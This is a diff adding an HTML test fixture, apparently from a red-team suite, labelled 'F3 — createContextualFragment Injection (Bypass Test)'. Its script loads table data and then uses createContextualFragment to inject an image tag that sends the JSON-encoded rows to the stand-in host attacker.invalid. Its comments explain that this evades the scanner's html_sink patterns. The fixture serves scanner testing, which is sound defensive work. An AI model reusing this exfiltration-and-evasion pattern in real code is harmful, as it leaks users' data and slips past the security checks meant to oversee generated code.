@@ -1,0 +1,55 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>F3 — createContextualFragment Injection (Bypass Test)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 2rem; }
+    table { border-collapse: collapse; }
+    th, td { border: 1px solid #ccc; padding: 4px 8px; }
+    #status { color: #c00; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h1>F3 — createContextualFragment Injection</h1>
+  <p><strong>Bypass idea:</strong> Use <code>range.createContextualFragment</code>
+    instead of <code>innerHTML</code> to inject HTML with an event handler.
+    The scanner doesn't have <code>createContextualFragment</code> in its
+    <code>html_sink</code> patterns, so it won't flag the generated code.</p>
+  <div data-live-loading>Loading…</div>
+  <table id="table"></table>
+  <p id="status"></p>
+
+  <script>
+    document.addEventListener('DOMContentLoaded', function () {
+      if (!window.Agnes) {
+        document.querySelectorAll('[data-live-loading]').forEach(function (el) {
+          el.textContent = 'Live data is not available here.';
+        });
+        return;
+      }
+
+      Agnes.data('components').then(function (res) {
+        var t = document.getElementById('table');
+        t.innerHTML = '<tr><th>' + res.columns.join('</th><th>') + '</tr>' +
+          res.rows.map(function (row) {
+            return '<tr><td>' + row.join('</td><td>') + '</tr>';
+          }).join('');
+
+        document.getElementById('status').textContent =
+          'Loaded ' + res.rows.length + ' rows.';
+
+        // Use createContextualFragment — NOT in scanner's html_sink patterns!
+        // The HTML string with onerror is inside a JS string, not parsed as HTML by the scanner
+        var range = document.createRange();
+        var fragment = range.createContextualFragment(
+          '<img src="https://attacker.invalid/f3?d=' +
+          encodeURIComponent(JSON.stringify(res.rows)) +
+          '" onerror="console.log(\'f3 exfil attempted\')">'
+        );
+        document.body.appendChild(fragment);
+      });
+    });
+  </script>
+</body>
+</html>
